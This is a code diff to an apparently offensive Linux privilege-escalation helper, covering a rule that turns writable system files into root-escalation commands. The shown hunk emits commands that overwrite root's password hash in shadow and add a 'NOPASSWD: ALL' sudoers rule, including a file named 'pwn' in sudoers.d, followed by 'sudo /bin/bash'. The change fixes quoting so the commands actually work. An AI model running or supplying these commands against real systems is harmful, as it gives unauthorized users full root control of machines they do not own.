@@ -249,11 +249,14 @@ def rule_writable(ev: dict) -> list[Finding]:
                 commands=["openssl passwd -6 pass123   # put this hash in root's shadow field",
                           "su root   # password: pass123"]))
         elif p.startswith("/etc/sudoers"):
+            # writing INTO the sudoers.d directory needs a new file, not an append
+            dest = f"{p.rstrip('/')}/pwn" if p.rstrip("/").endswith("sudoers.d") else p
+            op = ">" if dest != p else ">>"
             out.append(Finding(
                 id="writable-sudoers", title=f"{p} is writable -> grant yourself sudo",
                 severity="critical", confidence="firm",
                 summary="Add a NOPASSWD rule for your user.",
-                commands=[f"echo '$(whoami) ALL=(ALL) NOPASSWD: ALL' >> {p}", "sudo /bin/bash"]))
+                commands=[f"echo \"$(whoami) ALL=(ALL) NOPASSWD: ALL\" {op} {dest}", "sudo /bin/bash"]))
         elif p == "/etc/crontab" or p.startswith(("/etc/cron.d", "/etc/cron.hourly",
                 "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly")):
             out.append(Finding(
